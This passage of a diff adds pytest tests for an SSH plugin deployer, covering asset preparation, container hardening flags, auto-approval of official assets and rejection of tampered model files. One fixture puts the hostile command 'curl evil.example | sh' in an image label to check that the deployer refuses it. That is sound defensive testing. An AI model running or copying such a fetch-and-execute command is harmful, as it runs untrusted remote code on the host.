@@ -854,7 +854,10 @@ def test_runner_ssh_container_deploy_registers_real_installation_disconnects_and
     assert res["transfer_strategy"] == "reused_existing"
     assert res["ssh_bytes_transferred"] == 0
     assert res["container_id"] == cid_gen1
-    assert res["trial_ready"] is True
+    assert res["needs_asset_approval"] is True
+    assert res["auto_approved_assets"] is False
+    assert res["trial_ready"] is False
+    assert res["reachability"]["trial_ready"] is True
     assert res["failed_direction"] is None
     assert opened_clients[-1].closed is True
     assert plugins_api.calls == [("prepare", inst_id), ("activate", inst_id)]
@@ -4106,3 +4109,1073 @@ def test_runner_channel_jobs_verify_remote_bytes_and_bound_their_lifetime(
         api.shutdown()
         api.server_close()
         worker.join()
+
+
+def test_remote_prepare_assets_label_parsing_and_oneshot_execution() -> None:
+    image_ref = f"ghcr.io/yoao-labs/rapidocr-cuda@sha256:{'a' * 64}"
+    img_id = f"sha256:{'b' * 64}"
+    manifest_json = json.dumps(_sample_oci_manifest_dict(device="cuda"))
+
+    def _valid_handler(cmd: str, _client: _FakeSshClient) -> tuple[int, str, str]:
+        if cmd.startswith("docker image inspect "):
+            payload = [
+                {
+                    "Id": img_id,
+                    "Architecture": "amd64",
+                    "Os": "linux",
+                    "Config": {
+                        "Labels": {
+                            "io.yoao.plugin.manifest": manifest_json,
+                            "io.yoao.plugin.qualification-command": json.dumps(
+                                ["python3", "/app/qualify.py"]
+                            ),
+                            "io.yoao.plugin.prepare-assets-command": json.dumps(
+                                ["python3", "/app/prepare_assets.py"]
+                            ),
+                        }
+                    },
+                }
+            ]
+            return 0, json.dumps(payload), ""
+        if "mkdir -p -m 0700" in cmd and "realpath" in cmd:
+            return 0, "/home/ubuntu/.local/share/yoao/plugins/instances/inst-prep\n", ""
+        if cmd == "id -u && id -g":
+            return 0, "1000\n1000\n", ""
+        if "docker run --rm" in cmd:
+            return 0, "[prepare_assets] all models verified\n", ""
+        return 0, "", ""
+
+    client = _FakeSshClient(_valid_handler)
+    inspected = plugin_ssh_deployer.inspect_remote_plugin_image(
+        client,
+        image_target=image_ref,
+        pinned_artifact=image_ref,
+    )
+    assert inspected["prepare_assets_command"] == ["python3", "/app/prepare_assets.py"]
+    assert inspected["qualification_command"] == ["python3", "/app/qualify.py"]
+
+    res = plugin_ssh_deployer.run_remote_prepare_assets(
+        client,
+        installation_id="inst-prep",
+        registry_id=str(uuid.uuid4()),
+        image_ref=image_ref,
+        image_target=image_ref,
+        image_id=img_id,
+        prepare_assets_command=inspected["prepare_assets_command"],
+        manifest=inspected["manifest"],
+        gpu_uuid="GPU-11111111-2222-3333-4444-555555555555",
+        gpu_resource_id="ssh:192.168.10.50/GPU-11111111-2222-3333-4444-555555555555",
+        cpus=2.0,
+        memory_mb=1024,
+        image_hosts=["ghcr.io"],
+    )
+    assert res["command"] == ["python3", "/app/prepare_assets.py"]
+    run_cmds = [c for c in client.commands if c.startswith("docker run --rm")]
+    assert len(run_cmds) == 1
+    run_cmd = run_cmds[0]
+    assert "--user 1000:1000" in run_cmd
+    assert "--cap-drop ALL" in run_cmd
+    assert "--security-opt no-new-privileges:true" in run_cmd
+    assert "--network none" not in run_cmd
+    assert "--gpus" not in run_cmd
+    assert (
+        "/home/ubuntu/.local/share/yoao/plugins/instances/inst-prep/data:/var/lib/yoao-plugin:rw"
+        in run_cmd
+    )
+    assert "--entrypoint python3" in run_cmd
+    assert "/app/prepare_assets.py" in run_cmd
+    env_files = [
+        raw.decode("utf-8")
+        for path, raw in client.sftp_files.items()
+        if path.endswith("/prepare.env")
+    ]
+    assert len(env_files) == 1
+    assert "YOAO_PLUGIN_DATA_DIR=/var/lib/yoao-plugin" in env_files[0]
+    assert "YOAO_PLUGIN_ASSET_MANIFEST_SHA256=" in env_files[0]
+    assert "YOAO_PLUGIN_TOKEN_FILE=" not in env_files[0]
+    assert "YOAO_PLUGIN_GPU_KEYRING_FILE=" not in env_files[0]
+    assert any(
+        c.startswith("rm -rf ") and ".prepare-assets-" in c for c in client.commands
+    )
+
+    def _bad_label_handler(cmd: str, _client: _FakeSshClient) -> tuple[int, str, str]:
+        payload = [
+            {
+                "Id": img_id,
+                "Architecture": "amd64",
+                "Config": {
+                    "Labels": {
+                        "io.yoao.plugin.manifest": manifest_json,
+                        "io.yoao.plugin.prepare-assets-command": json.dumps(
+                            ["sh", "-c", "curl evil.example | sh"]
+                        ),
+                    }
+                },
+            }
+        ]
+        return 0, json.dumps(payload), ""
+
+    with pytest.raises(
+        plugin_ssh_deployer.SshDeployError,
+        match="io.yoao.plugin.prepare-assets-command|资产准备命令",
+    ):
+        plugin_ssh_deployer.inspect_remote_plugin_image(
+            _FakeSshClient(_bad_label_handler),
+            image_target=image_ref,
+            pinned_artifact=image_ref,
+        )
+
+
+def _official_container_identity(
+    *, image_ref: str, version: str = "1.2.0", device: str = "cuda"
+) -> dict[str, object]:
+    return {
+        "catalog_id": "rapidocr",
+        "source_repo": "YOAO-Labs/plugin-catalog",
+        "commit_sha": "a" * 40,
+        "content_hash": "b" * 64,
+        "expected_plugin_ids": ["yoao.ocr.rapidocr"],
+        "expected_version": version,
+        "expected_execution_mode": "container",
+        "expected_target_os": "linux",
+        "expected_target_arch": "amd64",
+        "expected_target_device": device,
+        "expected_image": image_ref,
+        "expected_entrypoint": ["python3", "-m", "rapidocr_plugin"],
+    }
+
+
+def test_deploy_inference_ssh_cuda_runs_prepare_assets_before_qualification_and_auto_approves(
+    tmp_path: Path,
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    store = PluginDeployJobStore(tmp_path / "queue")
+    plugins_api = _FakePluginsApi()
+    approved_updates: list[tuple[str, object]] = []
+
+    def _set_asset_approval(inst_id: str, upd: object):
+        approved_updates.append((inst_id, upd))
+        return {"revision": 1, "decision": upd.model_dump(mode="json")}
+
+    plugins_api.set_asset_approval = _set_asset_approval  # type: ignore[attr-defined]
+
+    fp = f"SHA256:{'B' * 43}"
+    gpu_uuid = "GPU-11111111-2222-3333-4444-555555555555"
+    image_ref = f"ghcr.io/yoao-labs/rapidocr-cuda@sha256:{'c' * 64}"
+    img_id = f"sha256:{'d' * 64}"
+
+    weight_bytes = b"rapidocr-onnx-weights-payload"
+    weight_sha = hashlib.sha256(weight_bytes).hexdigest()
+    assets_json_bytes = json.dumps(
+        {"files": [{"path": "v4/det/model.onnx", "sha256": weight_sha}]}
+    ).encode("utf-8")
+    asset_manifest_sha = hashlib.sha256(assets_json_bytes).hexdigest()
+
+    manifest_dict = _sample_manifest_dict(artifact=image_ref, device="cuda")
+    manifest_dict["asset_manifest_sha256"] = asset_manifest_sha
+    manifest = PluginManifest.model_validate(manifest_dict)
+
+    facts = plugin_ssh_deployer.RemoteHostFacts(
+        os_name="linux",
+        arch="x86_64",
+        docker_available=True,
+        nvidia_container_runtime_available=True,
+        uv_available=True,
+        free_disk_mb=50000,
+        gpus=[{"physical_gpu_uuid": gpu_uuid, "name": "RTX", "memory_mb": 24576}],
+        nvidia_driver_version="580.65",
+        port_in_use=False,
+        host_boot_id="ssh-gpu-prep-boot",
+    )
+
+    events_order: list[str] = []
+    remote_prepared = {"done": False}
+    opened_clients: list[_FakeSshClient] = []
+
+    def _fake_prepare(client, *, installation_id, prepare_assets_command, **kw):
+        assert prepare_assets_command == ["python3", "/app/prepare_assets.py"]
+        events_order.append("prepare_assets")
+        remote_prepared["done"] = True
+        return {"command": list(prepare_assets_command), "data_dir": "/tmp/data"}
+
+    def _fake_qual(
+        client,
+        *,
+        installation_id,
+        registry_id,
+        image_ref,
+        image_id,
+        gpu_uuid,
+        gpu_resource_id,
+        manifest,
+        **kw,
+    ):
+        assert remote_prepared["done"] is True, (
+            "prepare_assets must execute before remote CUDA qualification"
+        )
+        events_order.append("qualify")
+        rep, sha = _build_valid_cuda_lifecycle_report(
+            manifest=manifest,
+            image_id=image_id,
+            registry_id=registry_id,
+            gpu_resource_id=gpu_resource_id,
+            gpu_uuid=gpu_uuid,
+            driver=facts.nvidia_driver_version,
+        )
+        return {
+            "report": rep,
+            "sha256": sha,
+            "image_id": image_id,
+            "gpu_uuid": gpu_uuid,
+            "registry_id": registry_id,
+            "artifact": image_ref,
+            "remote_qualification_path": "/tmp/qualification.json",
+        }
+
+    def _fake_deploy(client, **kw):
+        events_order.append("deploy_container")
+        return {
+            "container_id": "e" * 64,
+            "image_id": img_id,
+            "host_boot_id": "ssh-gpu-prep-boot",
+        }
+
+    def _ssh_handler(cmd: str, _client: _FakeSshClient) -> tuple[int, str, str]:
+        if "python3 -c" in cmd and "assets.json" in cmd:
+            events_order.append("inspect_remote_assets")
+            return (
+                0,
+                json.dumps(
+                    {
+                        "found": True,
+                        "candidate": "assets.json",
+                        "raw_sha256": asset_manifest_sha,
+                        "raw_data": json.loads(assets_json_bytes.decode("utf-8")),
+                        "files": {
+                            "v4/det/model.onnx": {
+                                "missing": False,
+                                "path": "models/v4/det/model.onnx",
+                                "sha256": weight_sha,
+                                "size_bytes": len(weight_bytes),
+                            }
+                        },
+                    }
+                ),
+                "",
+            )
+        return 0, "", ""
+
+    def _open_client(**_kw):
+        c = _FakeSshClient(_ssh_handler)
+        opened_clients.append(c)
+        return c
+
+    def _probe_remote(host: str, port: int, token: str | None):
+        assert opened_clients[-1].closed is True
+        events_order.append("probe_remote")
+        return {"ready": True, "compute": {"effective_device": "cuda"}}, {}
+
+    monkeypatch.setattr(
+        plugin_ssh_deployer, "inspect_remote_host", lambda *a, **kw: facts
+    )
+    monkeypatch.setattr(
+        plugin_ssh_deployer,
+        "ensure_remote_image",
+        lambda *a, **kw: plugin_ssh_deployer.ImageTransferReport(
+            strategy="reused_existing",
+            ssh_bytes_transferred=0,
+            verified_image_id=img_id,
+            verified_arch="amd64",
+            verified_digest=f"sha256:{'c' * 64}",
+            image_target=image_ref,
+        ),
+    )
+    monkeypatch.setattr(
+        plugin_ssh_deployer,
+        "inspect_remote_plugin_image",
+        lambda *a, **kw: {
+            "image_id": img_id,
+            "architecture": "amd64",
+            "os": "linux",
+            "manifest": manifest,
+            "qualification_command": ["python3", "/app/qualify.py"],
+            "prepare_assets_command": ["python3", "/app/prepare_assets.py"],
+        },
+    )
+    monkeypatch.setattr(plugin_ssh_deployer, "run_remote_prepare_assets", _fake_prepare)
+    monkeypatch.setattr(plugin_ssh_deployer, "run_remote_qualification", _fake_qual)
+    monkeypatch.setattr(plugin_ssh_deployer, "deploy_remote_container", _fake_deploy)
+    monkeypatch.setattr(
+        plugin_ssh_deployer,
+        "probe_remote_return_path",
+        lambda *a, **kw: (True, "http://192.168.10.1:8000", "ok"),
+    )
+
+    runner = runner_mod.PluginDeployerRunner(
+        deployment="local",
+        api_url="http://192.168.10.1:8000",
+        state_root=tmp_path / "runner-state",
+        allowed_image_hosts=["ghcr.io"],
+        docker_network="yoao-plugins",
+        allowed_ports=[18100],
+        store=store,
+        api_client=SimpleNamespace(plugins=plugins_api),
+        api_token="runner-secret-api-token",
+        runtime=MagicMock(),
+        retirement_checker=lambda _id: None,
+        ssh_credential_consumer=lambda nid, **kw: {
+            "remote_node_id": nid,
+            "auth_method": "private_key",
+            "ssh_private_key": "fake-key",
+        },
+        ssh_client_factory=_open_client,
+        remote_endpoint_prober=_probe_remote,
+    )
+    runner.write_heartbeat()
+
+    remote_node_id = str(uuid.uuid4())
+    job = store.reserve(
+        action="deploy_inference_ssh",
+        payload={
+            "catalog_id": "rapidocr",
+            "name": "rapidocr-ssh-cuda",
+            "remote_node_id": remote_node_id,
+            "ssh_host": "192.168.10.50",
+            "ssh_port": 22,
+            "ssh_username": "ubuntu",
+            "expected_host_key_fingerprint": fp,
+            "runtime_mode": "container",
+            "image": image_ref,
+            "host_port": 8010,
+            "gpu_uuid": gpu_uuid,
+            "prepare_assets": True,
+            "source_tier": "official",
+            "auto_approve_official_assets": True,
+            "catalog_verified_official": True,
+            "catalog_expected_identity": _official_container_identity(
+                image_ref=image_ref, version="1.2.0", device="cuda"
+            ),
+        },
+        requested_by_id=str(uuid.uuid4()),
+        requested_by_role="super_admin",
+        expected_deployment="local",
+        expected_runner_id=runner.runner_id,
+    )
+    store.publish(job["id"])
+    finished = runner.poll_once()
+    assert finished is not None and finished["status"] == "succeeded", finished
+    assert events_order == [
+        "prepare_assets",
+        "qualify",
+        "deploy_container",
+        "inspect_remote_assets",
+        "probe_remote",
+    ]
+    res = finished["result"]
+    assert res["ran_prepare_assets"] is True
+    assert res["auto_approved_assets"] is True
+    assert res["needs_asset_approval"] is False
+    assert res["trial_ready"] is True
+    assert len(approved_updates) == 1
+    approved_inst_id, upd = approved_updates[0]
+    assert approved_inst_id == res["installation_id"]
+    assert upd.descriptor.asset_manifest_sha256 == asset_manifest_sha
+    assert upd.container_id == "e" * 64
+    assert upd.image_id == img_id
+    assert len(upd.inventory) == 1
+    assert upd.inventory[0].path == "models/v4/det/model.onnx"
+
+    events_order.clear()
+    remote_prepared["done"] = True
+    job_skip = store.reserve(
+        action="deploy_inference_ssh",
+        payload={
+            "catalog_id": "rapidocr",
+            "name": "rapidocr-ssh-skip-prep",
+            "remote_node_id": remote_node_id,
+            "ssh_host": "192.168.10.50",
+            "ssh_port": 22,
+            "ssh_username": "ubuntu",
+            "expected_host_key_fingerprint": fp,
+            "runtime_mode": "container",
+            "image": image_ref,
+            "host_port": 8011,
+            "gpu_uuid": gpu_uuid,
+            "prepare_assets": False,
+            "source_tier": "official",
+            "auto_approve_official_assets": False,
+            "catalog_verified_official": True,
+            "catalog_expected_identity": _official_container_identity(
+                image_ref=image_ref, version="1.2.0", device="cuda"
+            ),
+        },
+        requested_by_id=str(uuid.uuid4()),
+        requested_by_role="super_admin",
+        expected_deployment="local",
+        expected_runner_id=runner.runner_id,
+    )
+    store.publish(job_skip["id"])
+    finished_skip = runner.poll_once()
+    assert finished_skip is not None and finished_skip["status"] == "succeeded", (
+        finished_skip
+    )
+    assert "prepare_assets" not in events_order
+    assert finished_skip["result"]["ran_prepare_assets"] is False
+    assert finished_skip["result"]["auto_approved_assets"] is False
+    assert finished_skip["result"]["needs_asset_approval"] is True
+    assert finished_skip["result"]["trial_ready"] is False
+
+
+def test_deploy_inference_ssh_cleans_remote_state_on_qualify_failure_and_blocks_tampered_assets(
+    tmp_path: Path,
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    store = PluginDeployJobStore(tmp_path / "queue")
+    plugins_api = _FakePluginsApi()
+    plugins_api.set_asset_approval = MagicMock()  # type: ignore[attr-defined]
+
+    fp = f"SHA256:{'B' * 43}"
+    gpu_uuid = "GPU-11111111-2222-3333-4444-555555555555"
+    image_ref = f"ghcr.io/yoao-labs/rapidocr-cuda@sha256:{'c' * 64}"
+    img_id = f"sha256:{'d' * 64}"
+    assets_json_bytes = json.dumps(
+        {"files": [{"path": "v4/det/model.onnx", "sha256": "1" * 64}]}
+    ).encode("utf-8")
+    asset_manifest_sha = hashlib.sha256(assets_json_bytes).hexdigest()
+
+    manifest_dict = _sample_manifest_dict(artifact=image_ref, device="cuda")
+    manifest_dict["asset_manifest_sha256"] = asset_manifest_sha
+    manifest = PluginManifest.model_validate(manifest_dict)
+
+    facts = plugin_ssh_deployer.RemoteHostFacts(
+        os_name="linux",
+        arch="x86_64",
+        docker_available=True,
+        nvidia_container_runtime_available=True,
+        uv_available=True,
+        free_disk_mb=50000,
+        gpus=[{"physical_gpu_uuid": gpu_uuid, "name": "RTX", "memory_mb": 24576}],
+        nvidia_driver_version="580.65",
+        port_in_use=False,
+        host_boot_id="ssh-gpu-clean-boot",
+    )
+
+    removed_states: list[str] = []
+    uninstalled_ids: list[str] = []
+
+    monkeypatch.setattr(
+        plugin_ssh_deployer, "inspect_remote_host", lambda *a, **kw: facts
+    )
+    monkeypatch.setattr(
+        plugin_ssh_deployer,
+        "ensure_remote_image",
+        lambda *a, **kw: plugin_ssh_deployer.ImageTransferReport(
+            strategy="reused_existing",
+            ssh_bytes_transferred=0,
+            verified_image_id=img_id,
+            verified_arch="amd64",
+            verified_digest=f"sha256:{'c' * 64}",
+            image_target=image_ref,
+        ),
+    )
+    monkeypatch.setattr(
+        plugin_ssh_deployer,
+        "inspect_remote_plugin_image",
+        lambda *a, **kw: {
+            "image_id": img_id,
+            "architecture": "amd64",
+            "os": "linux",
+            "manifest": manifest,
+            "qualification_command": ["python3", "/app/qualify.py"],
+            "prepare_assets_command": ["python3", "/app/prepare_assets.py"],
+        },
+    )
+    monkeypatch.setattr(
+        plugin_ssh_deployer,
+        "run_remote_prepare_assets",
+        lambda *a, **kw: {"command": ["python3", "/app/prepare_assets.py"]},
+    )
+    monkeypatch.setattr(
+        plugin_ssh_deployer,
+        "remove_remote_instance_state",
+        lambda _client, *, installation_id: removed_states.append(installation_id),
+    )
+    monkeypatch.setattr(
+        plugin_ssh_deployer,
+        "manage_remote_instance",
+        lambda _client, *, installation_id, operation, **kw: (
+            uninstalled_ids.append(f"{operation}:{installation_id}") or {"ok": True}
+        ),
+    )
+
+    monkeypatch.setattr(
+        plugin_ssh_deployer,
+        "run_remote_qualification",
+        lambda *a, **kw: (_ for _ in ()).throw(
+            plugin_ssh_deployer.SshDeployError("simulated qualify failure")
+        ),
+    )
+
+    runner = runner_mod.PluginDeployerRunner(
+        deployment="local",
+        api_url="http://192.168.10.1:8000",
+        state_root=tmp_path / "runner-state",
+        allowed_image_hosts=["ghcr.io"],
+        docker_network="yoao-plugins",
+        allowed_ports=[18100],
+        store=store,
+        api_client=SimpleNamespace(plugins=plugins_api),
+        api_token="runner-secret-api-token",
+        runtime=MagicMock(),
+        retirement_checker=lambda _id: None,
+        ssh_credential_consumer=lambda nid, **kw: {
+            "remote_node_id": nid,
+            "auth_method": "private_key",
+            "ssh_private_key": "fake-key",
+        },
+        ssh_client_factory=lambda **_kw: _FakeSshClient(lambda _c, _cl: (0, "", "")),
+        remote_endpoint_prober=lambda *_a: ({"ready": True}, {}),
+    )
+    runner.write_heartbeat()
+
+    remote_node_id = str(uuid.uuid4())
+    job_qfail = store.reserve(
+        action="deploy_inference_ssh",
+        payload={
+            "catalog_id": "rapidocr",
+            "name": "rapidocr-qfail",
+            "remote_node_id": remote_node_id,
+            "ssh_host": "192.168.10.50",
+            "ssh_port": 22,
+            "ssh_username": "ubuntu",
+            "expected_host_key_fingerprint": fp,
+            "runtime_mode": "container",
+            "image": image_ref,
+            "host_port": 8012,
+            "gpu_uuid": gpu_uuid,
+            "prepare_assets": True,
+            "source_tier": "official",
+        },
+        requested_by_id=str(uuid.uuid4()),
+        requested_by_role="super_admin",
+        expected_deployment="local",
+        expected_runner_id=runner.runner_id,
+    )
+    store.publish(job_qfail["id"])
+    failed_q = runner.poll_once()
+    assert failed_q is not None and failed_q["status"] == "failed"
+    assert failed_q["requires_inspection"] is False
+    assert len(removed_states) == 1
+    assert ("cancel_prepared", removed_states[0]) in plugins_api.calls
+
+    monkeypatch.setattr(
+        plugin_ssh_deployer,
+        "run_remote_qualification",
+        lambda _client, *, installation_id, registry_id, image_ref, image_id, gpu_uuid, gpu_resource_id, manifest, **kw: (
+            (
+                lambda pair: {
+                    "report": pair[0],
+                    "sha256": pair[1],
+                    "image_id": image_id,
+                    "gpu_uuid": gpu_uuid,
+                    "registry_id": registry_id,
+                    "artifact": image_ref,
+                    "remote_qualification_path": "/tmp/qualification.json",
+                }
+            )(
+                _build_valid_cuda_lifecycle_report(
+                    manifest=manifest,
+                    image_id=image_id,
+                    registry_id=registry_id,
+                    gpu_resource_id=gpu_resource_id,
+                    gpu_uuid=gpu_uuid,
+                    driver=facts.nvidia_driver_version,
+                )
+            )
+        ),
+    )
+    monkeypatch.setattr(
+        plugin_ssh_deployer,
+        "deploy_remote_container",
+        lambda *a, **kw: {
+            "container_id": "f" * 64,
+            "image_id": img_id,
+            "host_boot_id": "ssh-gpu-clean-boot",
+        },
+    )
+
+    def _tampered_ssh_handler(cmd: str, _cl: _FakeSshClient) -> tuple[int, str, str]:
+        if "python3 -c" in cmd and "assets.json" in cmd:
+            return (
+                0,
+                json.dumps(
+                    {
+                        "found": True,
+                        "candidate": "assets.json",
+                        "raw_sha256": asset_manifest_sha,
+                        "raw_data": json.loads(assets_json_bytes.decode("utf-8")),
+                        "files": {
+                            "v4/det/model.onnx": {
+                                "missing": False,
+                                "path": "models/v4/det/model.onnx",
+                                "sha256": "9" * 64,
+                                "size_bytes": 12,
+                            }
+                        },
+                    }
+                ),
+                "",
+            )
+        return 0, "", ""
+
+    runner._ssh_client_factory = lambda **_kw: _FakeSshClient(_tampered_ssh_handler)
+    job_tamper = store.reserve(
+        action="deploy_inference_ssh",
+        payload={
+            "catalog_id": "rapidocr",
+            "name": "rapidocr-tamper",
+            "remote_node_id": remote_node_id,
+            "ssh_host": "192.168.10.50",
+            "ssh_port": 22,
+            "ssh_username": "ubuntu",
+            "expected_host_key_fingerprint": fp,
+            "runtime_mode": "container",
+            "image": image_ref,
+            "host_port": 8013,
+            "gpu_uuid": gpu_uuid,
+            "prepare_assets": True,
+            "source_tier": "official",
+            "auto_approve_official_assets": True,
+            "catalog_verified_official": True,
+            "catalog_expected_identity": _official_container_identity(
+                image_ref=image_ref, version="1.2.0", device="cuda"
+            ),
+        },
+        requested_by_id=str(uuid.uuid4()),
+        requested_by_role="super_admin",
+        expected_deployment="local",
+        expected_runner_id=runner.runner_id,
+    )
+    store.publish(job_tamper["id"])
+    failed_t = runner.poll_once()
+    assert failed_t is not None and failed_t["status"] == "failed"
+    assert "摘要不匹配" in str(failed_t.get("error") or "")
+    assert failed_t["requires_inspection"] is False
+    assert any(item.startswith("uninstall:") for item in uninstalled_ids)
+    assert not any(call[0] == "activate" for call in plugins_api.calls)
+    plugins_api.set_asset_approval.assert_not_called()
+
+
+def test_ssh_update_runs_prepare_assets_before_qualification_and_auto_approves_updated_assets(
+    tmp_path: Path,
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    store = PluginDeployJobStore(tmp_path / "queue")
+    plugins_api = _FakePluginsApi()
+    approved_updates: list[tuple[str, object]] = []
+
+    def _set_asset_approval(inst_id: str, upd: object):
+        approved_updates.append((inst_id, upd))
+        return {"revision": 1, "decision": upd.model_dump(mode="json")}
+
+    plugins_api.set_asset_approval = _set_asset_approval  # type: ignore[attr-defined]
+    plugins_api.asset_approval = lambda _id: SimpleNamespace(revision=0, decision=None)  # type: ignore[attr-defined]
+
+    fp = f"SHA256:{'B' * 43}"
+    gpu_uuid = "GPU-11111111-2222-3333-4444-555555555555"
+    gpu_res_id = f"ssh:192.168.10.50/{gpu_uuid}"
+    old_image = f"ghcr.io/yoao-labs/rapidocr-cuda@sha256:{'1' * 64}"
+    cand_image = f"ghcr.io/yoao-labs/rapidocr-cuda@sha256:{'2' * 64}"
+    cand_img_id = f"sha256:{'3' * 64}"
+    remote_node_id = str(uuid.uuid4())
+
+    old_manifest_dict = _sample_manifest_dict(artifact=old_image, device="cuda")
+    old_manifest_dict["version"] = "1.0.0"
+    old_manifest_dict["asset_manifest_sha256"] = "a" * 64
+    old_manifest = PluginManifest.model_validate(old_manifest_dict)
+
+    weight_bytes = b"rapidocr-v2-weights"
+    weight_sha = hashlib.sha256(weight_bytes).hexdigest()
+    cand_assets_bytes = json.dumps(
+        {"files": [{"path": "v5/det/model.onnx", "sha256": weight_sha}]}
+    ).encode("utf-8")
+    cand_asset_sha = hashlib.sha256(cand_assets_bytes).hexdigest()
+    cand_manifest_dict = _sample_manifest_dict(artifact=cand_image, device="cuda")
+    cand_manifest_dict["version"] = "2.0.0"
+    cand_manifest_dict["asset_manifest_sha256"] = cand_asset_sha
+    cand_manifest = PluginManifest.model_validate(cand_manifest_dict)
+
+    from yoao_inference_contract.plugin import (
+        PluginActivateRequest,
+        PluginLaunchReceipt,
+        PluginResourceBinding,
+        PreparePluginInstallation,
+    )
+
+    old_inst_uuid = uuid.uuid4()
+    binding = PluginResourceBinding(
+        gpu_resource_id=gpu_res_id,
+        physical_gpu_uuid=gpu_uuid,
+        logical_device="cuda:0",
+    )
+    old_prep = plugins_api.prepare(
+        PreparePluginInstallation(
+            installation_id=old_inst_uuid,
+            name="rapidocr-ssh-cuda",
+            url="http://192.168.10.50:8010",
+            auth_token="0" * 64,
+            manifest=old_manifest,
+            resource=binding,
+        )
+    )
+    old_id = str(old_inst_uuid)
+    old_act = plugins_api.activate(
+        old_id,
+        PluginActivateRequest(
+            expected_revision=old_prep.installation.revision,
+            receipt=PluginLaunchReceipt(
+                installation_id=old_inst_uuid,
+                registry_id=old_prep.registry_id,
+                artifact=old_image,
+                image_id=f"sha256:{'9' * 64}",
+                container_id="9" * 64,
+                resource=binding,
+            ),
+        ),
+    )
+
+    state_root = tmp_path / "runner-state"
+    old_state_dir = state_root / old_id
+    old_state_dir.mkdir(parents=True, mode=0o700)
+    ssh_target = {
+        "installation_id": old_id,
+        "remote_node_id": remote_node_id,
+        "ssh_host": "192.168.10.50",
+        "ssh_port": 22,
+        "ssh_username": "ubuntu",
+        "expected_host_key_fingerprint": fp,
+        "auth_method": "private_key",
+        "runtime_mode": "container",
+        "host_port": 8010,
+        "container_port": 8000,
+    }
+    (old_state_dir / "receipt.json").write_text(
+        json.dumps(
+            {
+                "delivery_mode": "ssh",
+                "execution_mode": "container",
+                "installation_id": old_id,
+                "registry_id": str(old_prep.registry_id),
+                "name": "rapidocr-ssh-cuda",
+                "host_port": 8010,
+                "container_port": 8000,
+                "cpus": 2.0,
+                "image": old_image,
+                "verified_image_id": f"sha256:{'9' * 64}",
+                "launch": {"container_id": "9" * 64, "image_id": f"sha256:{'9' * 64}"},
+                "resource": binding.model_dump(mode="json"),
+                "ssh_target": ssh_target,
+            }
+        ),
+        encoding="utf-8",
+    )
+
+    facts = plugin_ssh_deployer.RemoteHostFacts(
+        os_name="linux",
+        arch="x86_64",
+        docker_available=True,
+        nvidia_container_runtime_available=True,
+        uv_available=True,
+        free_disk_mb=50000,
+        gpus=[{"physical_gpu_uuid": gpu_uuid, "name": "RTX", "memory_mb": 24576}],
+        nvidia_driver_version="580.65",
+        port_in_use=False,
+        host_boot_id="ssh-gpu-upd-boot",
+    )
+
+    order: list[str] = []
+
+    monkeypatch.setattr(
+        plugin_ssh_deployer, "inspect_remote_host", lambda *a, **kw: facts
+    )
+    monkeypatch.setattr(
+        plugin_ssh_deployer,
+        "ensure_remote_image",
+        lambda *a, **kw: plugin_ssh_deployer.ImageTransferReport(
+            strategy="reused_existing",
+            ssh_bytes_transferred=0,
+            verified_image_id=cand_img_id,
+            verified_arch="amd64",
+            verified_digest=f"sha256:{'2' * 64}",
+            image_target=cand_image,
+        ),
+    )
+    monkeypatch.setattr(
+        plugin_ssh_deployer,
+        "inspect_remote_plugin_image",
+        lambda *a, **kw: {
+            "image_id": cand_img_id,
+            "architecture": "amd64",
+            "os": "linux",
+            "manifest": cand_manifest,
+            "qualification_command": ["python3", "/app/qualify.py"],
+            "prepare_assets_command": ["python3", "/app/prepare_assets.py"],
+        },
+    )
+    monkeypatch.setattr(
+        plugin_ssh_deployer,
+        "run_remote_prepare_assets",
+        lambda *a, **kw: (
+            order.append("prepare_assets")
+            or {"command": ["python3", "/app/prepare_assets.py"]}
+        ),
+    )
+    monkeypatch.setattr(
+        plugin_ssh_deployer,
+        "run_remote_qualification",
+        lambda _client, *, installation_id, registry_id, image_ref, image_id, gpu_uuid, gpu_resource_id, manifest, **kw: (
+            order.append("qualify")
+            or (
+                lambda pair: {
+                    "report": pair[0],
+                    "sha256": pair[1],
+                    "image_id": image_id,
+                    "gpu_uuid": gpu_uuid,
+                    "registry_id": registry_id,
+                    "artifact": image_ref,
+                    "remote_qualification_path": "/tmp/qualification.json",
+                }
+            )(
+                _build_valid_cuda_lifecycle_report(
+                    manifest=manifest,
+                    image_id=image_id,
+                    registry_id=registry_id,
+                    gpu_resource_id=gpu_resource_id,
+                    gpu_uuid=gpu_uuid,
+                    driver=facts.nvidia_driver_version,
+                )
+            )
+        ),
+    )
+    monkeypatch.setattr(
+        plugin_ssh_deployer,
+        "deploy_remote_container",
+        lambda *a, **kw: (
+            order.append("deploy_container")
+            or {
+                "container_id": "4" * 64,
+                "image_id": cand_img_id,
+                "host_boot_id": "ssh-gpu-upd-boot",
+            }
+        ),
+    )
+    monkeypatch.setattr(
+        plugin_ssh_deployer,
+        "manage_remote_instance",
+        lambda *a, **kw: {"ok": True},
+    )
+    monkeypatch.setattr(
+        plugin_ssh_deployer,
+        "verify_remote_instance_identity",
+        lambda *a, **kw: {"ok": True, "container_id": "9" * 64},
+    )
+
+    def _upd_ssh_handler(cmd: str, _cl: _FakeSshClient) -> tuple[int, str, str]:
+        if "python3 -c" in cmd and "assets.json" in cmd:
+            order.append("inspect_remote_assets")
+            return (
+                0,
+                json.dumps(
+                    {
+                        "found": True,
+                        "candidate": "assets.json",
+                        "raw_sha256": cand_asset_sha,
+                        "raw_data": json.loads(cand_assets_bytes.decode("utf-8")),
+                        "files": {
+                            "v5/det/model.onnx": {
+                                "missing": False,
+                                "path": "models/v5/det/model.onnx",
+                                "sha256": weight_sha,
+                                "size_bytes": len(weight_bytes),
+                            }
+                        },
+                    }
+                ),
+                "",
+            )
+        return 0, "", ""
+
+    runner = runner_mod.PluginDeployerRunner(
+        deployment="local",
+        api_url="http://127.0.0.1:8000",
+        state_root=state_root,
+        allowed_image_hosts=["ghcr.io"],
+        docker_network="yoao-plugins",
+        allowed_ports=[18100],
+        store=store,
+        api_client=SimpleNamespace(plugins=plugins_api),
+        api_token="runner-secret-api-token",
+        runtime=MagicMock(),
+        retirement_checker=lambda _id: None,
+        ssh_credential_consumer=lambda nid, **kw: {
+            "remote_node_id": nid,
+            "auth_method": "private_key",
+            "ssh_private_key": "fake-key",
+        },
+        ssh_client_factory=lambda **_kw: _FakeSshClient(_upd_ssh_handler),
